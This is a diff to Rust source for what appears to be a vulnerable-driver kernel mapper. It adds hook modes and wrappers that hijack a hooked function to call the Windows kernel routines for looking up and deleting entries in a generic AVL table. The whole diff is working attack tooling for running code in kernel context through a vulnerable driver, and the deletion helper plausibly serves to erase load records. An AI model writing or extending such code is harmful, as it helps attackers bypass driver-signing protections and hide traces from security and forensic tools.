@@ -1,5 +1,5 @@
 use libloading::Symbol;
-use winkernl_rs::sys::{NTSTATUS, POOL_TYPE};
+use winkernl_rs::sys::{BOOLEAN, NTSTATUS, POOL_TYPE, PRTL_AVL_TABLE, PVOID};
 use x86_64::VirtAddr;
 use crate::DriverMap;
 use crate::mapper::{FuncHook, HookMode, VulnDriverMap};
@@ -67,6 +67,14 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         self.change_hook_on(addr, HookMode::OnCustomHandler)
     }
 
+    pub fn change_hook_on_rtl_lookup_avl(&mut self) -> Result<(), MapErr<T::E>> {
+        self.change_hook_on(self.rtl_lookup_elm_table_avl, HookMode::RtlLookupElementGenericTableAvl)
+    }
+
+
+    pub fn change_hook_on_rtl_delete_entry_avl(&mut self) -> Result<(), MapErr<T::E>> {
+        self.change_hook_on(self.rtl_delete_elm_avl, HookMode::RtlDeleteElementGenericTableAvl)
+    }
 
     pub fn raw_allocate_pool(&mut self, pool_type: POOL_TYPE, num_bytes: usize) -> Result<u64, MapErr<T::E>> {
         if !self.func_hook.as_ref().map(|f|f.hook_mod == HookMode::OnExAllocPool).unwrap_or(false) {
@@ -100,6 +108,29 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         unsafe {
             let ntopen: Symbol<extern "system" fn() -> NTSTATUS> = self.lib_hook.get(FUNC_HOOK_NAME).map_err(|_| MapErr::GetSymbol(FUNC_HOOK_NAME.into()))?;
             Ok(ntopen())
+        }
+    }
+
+    pub fn call_rtl_lookup_elm<V>(&mut self, table: PRTL_AVL_TABLE, buf: &mut V) -> Result<*const V, MapErr<T::E>> {
+        if self.func_hook.as_ref().is_none_or(|f| f.hook_mod != HookMode::RtlLookupElementGenericTableAvl) {
+            self.change_hook_on_rtl_lookup_avl()?;
+        }
+        unsafe {
+            let ntopen: Symbol<extern "system" fn(PRTL_AVL_TABLE, PVOID) -> PVOID> = self.lib_hook.get(FUNC_HOOK_NAME).map_err(|_| MapErr::GetSymbol(FUNC_HOOK_NAME.into()))?;
+            let result = ntopen(table, buf as *mut V as _);
+            Ok(&*(result as *const V))
+        }
+    }
+
+
+    pub fn call_rtl_delete_elm(&mut self, table: PRTL_AVL_TABLE, entry: PVOID) -> Result<bool, MapErr<T::E>> {
+        if self.func_hook.as_ref().is_none_or(|f| f.hook_mod != HookMode::RtlDeleteElementGenericTableAvl) {
+            self.change_hook_on_rtl_delete_entry_avl()?;
+        }
+        unsafe {
+            let ntopen: Symbol<extern "system" fn(PRTL_AVL_TABLE, PVOID) -> BOOLEAN> = self.lib_hook.get(FUNC_HOOK_NAME).map_err(|_| MapErr::GetSymbol(FUNC_HOOK_NAME.into()))?;
+            let result = ntopen(table, entry);
+            Ok(result != 0)
         }
     }
 }
